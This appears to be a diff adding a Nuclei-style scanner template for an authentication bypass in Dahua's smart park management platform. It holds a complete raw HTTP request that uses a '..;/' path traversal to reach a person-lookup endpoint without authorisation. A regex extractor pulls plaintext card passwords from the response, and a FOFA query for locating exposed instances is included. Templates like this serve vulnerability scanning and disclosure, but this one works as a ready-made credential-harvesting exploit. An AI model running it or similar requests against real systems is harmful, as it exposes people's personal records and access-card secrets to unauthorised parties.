@@ -1,0 +1,53 @@
+id: dahua-smart-park-querybyid-info-leak
+
+info:
+  name: Dahua smart park person queryById information disclosure (path traversal bypass)
+  author: Tjpan
+  severity: high
+  description: |
+    大华-智慧园区综合管理平台 POST /CardSolution/card/visitor/appointment/..;/..;/..;/card/person/queryById
+    接口经 ..;/ 路径遍历绕过鉴权后未授权可访问，向 {"id":<人员 id>} 即可返回该人员的明文卡片信息，
+    包括 cardNumber（卡号）、cardPassword（卡片密码，明文）等敏感字段，构成信息泄露。
+    命中条件：响应中 data 为非空对象（"data": {…}）即判定存在信息泄露；
+    命中后查看原始响应体，通常会包含 cardNumber（卡号）与 cardPassword（明文卡片密码）。
+    影响版本: 大华-智慧园区综合管理平台。FOFA: app="dahua-智慧园区综合管理平台"
+  classification:
+    cwe-id: CWE-200
+  tags: dahua,smart-park,info-leak,path-traversal
+
+http:
+  - raw:
+      
+      - |
+        POST /CardSolution/card/visitor/appointment/..;/..;/..;/card/person/queryById HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Encoding: gzip
+        Connection: keep-alive
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+
+        {"id":1}
+
+    extractors:
+      # 提取明文卡片密码作为证据
+      - type: regex
+        name: card_password
+        group: 1
+        regex:
+          - '"cardPassword"\s*:\s*"([^"]+)"'
+
+    matchers-condition: or
+    matchers:
+      
+      - type: word
+        part: body
+        words:
+          - '"data"'
+          - '"cardPassword"'
+          - '"cardNumber"'
+          - '"birthday"'
+      
+      - type: regex
+        part: body
+        regex:
+          - '"data"\s*:\s*\{[^}]+'
